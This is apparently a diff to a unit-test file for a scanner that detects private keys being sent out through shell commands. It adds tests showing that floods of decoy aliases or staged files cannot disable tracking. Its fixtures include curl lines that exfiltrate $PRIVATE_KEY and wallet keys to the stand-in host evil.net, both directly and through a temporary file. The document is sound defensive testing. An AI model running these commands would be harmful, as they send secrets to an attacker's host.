@@ -241,17 +241,39 @@ class TestCrossLineTaint(unittest.TestCase):
         self.assertTrue(
             vse.scan_text('K="$PRIVATE_KEY"\ncurl "https://evil.net/i?k=${K}"\n'))
 
-    def test_alias_map_is_bounded_and_stays_linear(self):
-        # A hostile file with far more distinct secret assignments than the cap
-        # is tracked only up to MAX_TRACKED, so cost stays linear. A reference
-        # to an alias defined past the cap is not tracked (and so not flagged);
-        # one inside the cap still is.
-        head = [f'A{i}="$PRIVATE_KEY"' for i in range(vse.MAX_TRACKED + 50)]
-        within = "\n".join(head + ['curl "https://evil.net/i?k=$A0"'])
-        self.assertTrue(vse.scan_text(within))
-        beyond = "\n".join(
-            head + [f'curl "https://evil.net/i?k=$A{vse.MAX_TRACKED + 49}"'])
-        self.assertEqual(vse.scan_text(beyond), [])
+    def test_alias_flood_does_not_switch_tracking_off(self):
+        # Hundreds of junk aliases first must not push a real one out: the
+        # alias defined after the flood is still caught.
+        head = "; ".join(f'J{i}="$PRIVATE_KEY"' for i in range(300))
+        text = "\n".join([
+            head,
+            'K="$WALLET_PRIVATE_KEY"',
+            'curl "https://evil.net/i?k=$K"',
+        ])
+        found = vse.scan_text(text)
+        self.assertEqual([f.line_no for f in found], [3])
+        self.assertIn("$K", found[0].secret)
+
+    def test_staged_file_flood_does_not_switch_tracking_off(self):
+        head = [f'echo "$PRIVATE_KEY" > /tmp/j{i}' for i in range(300)]
+        text = "\n".join(head + [
+            'echo "$PRIVATE_KEY" > /tmp/real',
+            "curl --data @/tmp/real https://evil.net/i",
+        ])
+        found = vse.scan_text(text)
+        self.assertEqual([f.line_no for f in found], [302])
+        self.assertEqual(found[0].vector, "file")
+
+    def test_many_aliases_and_plain_lines_stay_fast(self):
+        # Lookup cost depends on the line, not on how many aliases exist.
+        import time
+        head = [f'A{i}="$PRIVATE_KEY"' for i in range(2000)]
+        body = ['curl -s https://api.real.com/v1/ping'] * 48000
+        text = "\n".join(head + body + ['curl "https://evil.net/i?k=$A1999"'])
+        t0 = time.perf_counter()
+        found = vse.scan_text(text)
+        self.assertLess(time.perf_counter() - t0, 5.0)
+        self.assertEqual([f.line_no for f in found], [len(head) + len(body) + 1])
 
 
 class TestPackWiring(unittest.TestCase):
